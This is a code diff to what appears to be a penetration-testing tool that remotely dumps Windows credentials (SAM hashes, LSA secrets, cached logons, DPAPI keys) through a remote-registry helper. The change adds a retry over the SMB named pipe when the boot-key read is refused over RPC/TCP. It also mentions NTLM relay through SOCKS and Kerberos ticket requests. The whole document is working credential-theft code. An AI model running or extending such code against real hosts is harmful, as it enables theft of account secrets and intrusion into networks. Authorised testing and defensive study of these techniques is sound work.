@@ -204,8 +204,8 @@ def parse_args():
 
 # ── Subprocess wrappers ───────────────────────────────────────────────────────
 
-def _run(binary, subcmd, auth, extra, verbose=False, timeout=90):
-    return _common_run(binary, subcmd, auth, extra, verbose, timeout)
+def _run(binary, subcmd, auth, extra, verbose=False, timeout=90, **kw):
+    return _common_run(binary, subcmd, auth, extra, verbose, timeout, **kw)
 
 def _reg(subcmd, auth, host, extra, verbose=False, timeout=90):
     return _run(REG_BIN, subcmd, auth, [host] + extra, verbose, timeout)[0]
@@ -2130,9 +2130,12 @@ def dump_host(host, args, auth):
         need_syskey = args.sam or args.lsa or args.cache
         _reg_auth_failed = False
         _reg_fail_rc     = 0
+        _reg_fail_why    = ''
         # Relay mode: Titanis Reg normally uses RPC-over-TCP (port 135) which
         # ntlmrelayx SOCKS cannot relay. -PreferSmb forces named-pipe transport
-        # so all connections stay on port 445.
+        # so all connections stay on port 445. It is also the retry below: the
+        # TCP session can carry a different token than SMB (seen: service start
+        # allowed as this user, registry read denied).
         _smb_flags = ['-PreferSmb'] if getattr(args, 'no_pass', False) else []
 
         with _RemoteRegistry(host if need_syskey else None, auth,
@@ -2140,13 +2143,23 @@ def dump_host(host, args, auth):
             if need_syskey:
                 if args.verbose:
                     print(f'[*] {host}: syskey', file=sys.stderr)
-                sk_raw, sk_rc = _run(REG_BIN, 'syskey', auth,
-                                     [host, '-BackupSemantics'] + _smb_flags,
-                                     verbose=args.verbose)
+                sk_raw, sk_rc, sk_err = _run(REG_BIN, 'syskey', auth,
+                                             [host, '-BackupSemantics'] + _smb_flags,
+                                             verbose=args.verbose, with_stderr=True)
+                if _syskey_from_output(sk_raw) == '(not retrieved)' and '-PreferSmb' not in _smb_flags:
+                    print(f'[*] {host}: syskey refused over RPC/TCP, retrying over the named pipe (-PreferSmb)',
+                          file=sys.stderr)
+                    sk_raw, sk_rc, sk_err = _run(REG_BIN, 'syskey', auth,
+                                                 [host, '-BackupSemantics', '-PreferSmb'],
+                                                 verbose=args.verbose, with_stderr=True)
+                    if _syskey_from_output(sk_raw) != '(not retrieved)':
+                        _smb_flags = ['-PreferSmb']
                 syskey_val = _syskey_from_output(sk_raw)
                 if syskey_val == '(not retrieved)':
                     _reg_auth_failed = True
                     _reg_fail_rc     = sk_rc
+                    _reg_fail_why    = next((l.strip() for l in (sk_err or '').splitlines()
+                                             if 'Exception' in l or 'ERROR_' in l), '')
                 else:
                     syskey_line = f'[*] SYSKEY: {syskey_val}'
                     if args.sam:   sec_sam.append(syskey_line)
@@ -2181,13 +2194,20 @@ def dump_host(host, args, auth):
                     _dump_cache(host, cache_raw, nlkm_hex, sec_cache)
 
         if _reg_auth_failed:
-            msg = (f'[!] {host} — authentication failed '
-                   f'(Reg returned no output, rc={_reg_fail_rc})\n'
-                   f'    Kerberos: ccache must have a cifs/ SPN — '
-                   f'getST.py -spn cifs/{host} ...\n'
-                   f'    Password/hash: verify credentials and network access')
+            why = _reg_fail_why or f'Reg returned no output (rc={_reg_fail_rc})'
+            if 'ACCESS_DENIED' in why:
+                msg = (f'[!] {host} — registry read refused: {why}\n'
+                       f'    Not a logon failure: the SCM session worked (RemoteRegistry start/stop), but the\n'
+                       f'    registry session did not carry an admin token - check local Administrators membership\n'
+                       f'    on the host (local accounts get a filtered token over the network)')
+                status = 'registry read refused (no admin token on the registry session)'
+            else:
+                msg = (f'[!] {host} — syskey not retrieved: {why}\n'
+                       f'    Kerberos: ccache must have a cifs/ SPN — getST.py -spn cifs/{host} ...\n'
+                       f'    Password/hash: verify credentials and network access (RPC 135 + dynamic ports, or 445)')
+                status = 'syskey not retrieved'
             print(msg, file=sys.stderr)
-            return 'auth_failed', []
+            return status, []
 
     if getattr(args, 'dpapi', False):
         _dump_dpapi(host, args, auth, dpapi_system_hex, sam_hashes, sec_dpapi,
